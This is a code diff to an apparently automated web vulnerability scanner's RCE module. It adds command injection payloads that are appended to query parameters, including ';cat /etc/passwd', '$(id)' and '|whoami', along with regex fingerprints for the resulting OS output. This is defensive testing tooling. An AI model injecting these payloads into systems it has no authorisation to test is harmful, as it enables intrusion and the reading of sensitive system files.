@@ -21,6 +21,39 @@ class RCEScanner(BaseScanner):
     def __init__(self, config=None, client=None):
         super().__init__(config, client)
 
+    # Output-based detection patterns (OS command output fingerprints)
+    OUTPUT_PATTERNS = [
+        # /etc/passwd
+        (r'root:.*:0:0:', "OS_PASSWD_FILE", "linux"),
+        # id / whoami output
+        (r'uid=\d+\(\w+\)\s+gid=\d+', "OS_ID_OUTPUT", "linux"),
+        # Windows systeminfo
+        (r'Windows\s+\w+\s+\[Version\s+[\d.]+\]', "WINDOWS_VERSION", "windows"),
+        # uname -a
+        (r'Linux\s+\S+\s+\d+\.\d+\.\d+', "UNAME_OUTPUT", "linux"),
+        # ifconfig / ip addr
+        (r'inet\s+\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}', "NETWORK_CONFIG", "linux"),
+        # ping output
+        (r'(\d+)\s+bytes\s+from\s+\d{1,3}\.\d{1,3}', "PING_OUTPUT", "any"),
+        # ls / dir output after injection
+        (r'(?:total\s+\d+|Directory\s+of\s+)', "DIRECTORY_LISTING", "any"),
+    ]
+
+    # Output-based RCE payloads (produce visible output)
+    OUTPUT_PAYLOADS = [
+        # Command separator + id
+        (";id", "linux"), ("|id", "linux"), ("&&id", "linux"),
+        ("`id`", "linux"), ("$(id)", "linux"),
+        # Command separator + cat /etc/passwd
+        (";cat /etc/passwd", "linux"), ("|cat /etc/passwd", "linux"),
+        ("&&cat /etc/passwd", "linux"),
+        # Windows
+        ("|whoami", "windows"), ("&whoami", "windows"),
+        # Backtick + subshell
+        (";echo v8_rce_$(whoami)_confirmed", "linux"),
+        ("|echo v8_rce_%username%_confirmed", "windows"),
+    ]
+
     async def scan(self, target: str) -> List[Vulnerability]:
         vulnerabilities: List[Vulnerability] = []
         
@@ -40,28 +73,90 @@ class RCEScanner(BaseScanner):
 
         for param, values in query_params.items():
             logger.debug(f"[{self.scanner_name}] Scanning param: {param}")
+            found = False
             
-            # Test Linux and Windows payloads
+            # ── Phase 1: Output-based detection (fastest, most reliable) ──
+            for payload, os_type in self.OUTPUT_PAYLOADS:
+                vuln = await self._test_output_rce(target, query_params, param, payload, baseline.get('text', ''))
+                if vuln:
+                    vulnerabilities.append(vuln)
+                    found = True
+                    break
+            
+            if found:
+                continue
+            
+            # ── Phase 2: Time-based blind detection ──
             for os_type in ["linux", "windows"]:
                 payloads = PayloadGenerator.generate_rce_payloads(os_type)
-                
                 for payload in payloads:
                     vuln = await self._test_time_based_rce(
                         target, query_params, param, payload, baseline['latency']
                     )
                     if vuln:
                         vulnerabilities.append(vuln)
-                        # High confidence finding, stop injecting on this param to be safe
-                        break 
+                        found = True
+                        break
+                if found:
+                    break
         
         return vulnerabilities
 
+    async def _test_output_rce(self, url: str, params: Dict, param: str, payload: str, baseline_body: str) -> Any:
+        """Test for RCE by checking if command output appears in response."""
+        import re as _re
+        target_url = self._inject_param(url, params, param, payload)
+        
+        try:
+            resp = await self.client.get(target_url, timeout=10, vuln_type="rce")
+            if not resp or not resp.text:
+                return None
+            
+            body = resp.text
+            
+            # Check for V8 marker
+            if "v8_rce_" in body and "_confirmed" in body:
+                return Vulnerability(
+                    vuln_type="RCE (Command Injection)",
+                    url=target_url,
+                    severity=Severity.CRITICAL,
+                    description=f"OS Command Injection confirmed in parameter '{param}'",
+                    evidence=f"Command output detected in response: v8_rce marker found",
+                    param=param,
+                    payload=payload,
+                    extra_data={"technique": "OUTPUT_BASED", "marker": "v8_rce_confirmed"}
+                )
+            
+            # Check for known OS output patterns NOT in baseline
+            for pattern, label, os_type in self.OUTPUT_PATTERNS:
+                matches_in_response = _re.findall(pattern, body, _re.I)
+                matches_in_baseline = _re.findall(pattern, baseline_body, _re.I) if baseline_body else []
+                
+                if matches_in_response and not matches_in_baseline:
+                    return Vulnerability(
+                        vuln_type="RCE (Command Injection)",
+                        url=target_url,
+                        severity=Severity.CRITICAL,
+                        description=f"OS Command Injection in parameter '{param}' — {label}",
+                        evidence=f"Command output detected: {matches_in_response[0][:100]}",
+                        param=param,
+                        payload=payload,
+                        extra_data={"technique": "OUTPUT_BASED", "pattern": label, "os_type": os_type}
+                    )
+        except Exception as e:
+            logger.debug(f"[{self.scanner_name}] Output RCE test failed: {e}")
+        
+        return None
+
     async def _measure_baseline(self, url: str) -> Dict:
-        """Measure baseline latency."""
+        """Measure baseline latency and capture response text."""
         try:
             start = time.time()
-            await self.client.get(url, timeout=10)
-            return {"latency": time.time() - start}
+            resp = await self.client.get(url, timeout=10)
+            return {
+                "latency": time.time() - start,
+                "text": resp.text if resp else "",
+            }
         except Exception:
             return {}
 
@@ -83,7 +178,7 @@ class RCEScanner(BaseScanner):
             # Threshold: Duration must be significantly higher than baseline + delay
             if duration >= expected_delay - 1.0 and duration > baseline + 2.0:
                  return Vulnerability(
-                    type="RCE (Blind Time-Based)",
+                    vuln_type="RCE (Blind Time-Based)",
                     url=target_url,
                     severity=Severity.CRITICAL,
                     description=f"OS Command Injection detected in parameter '{param}'",
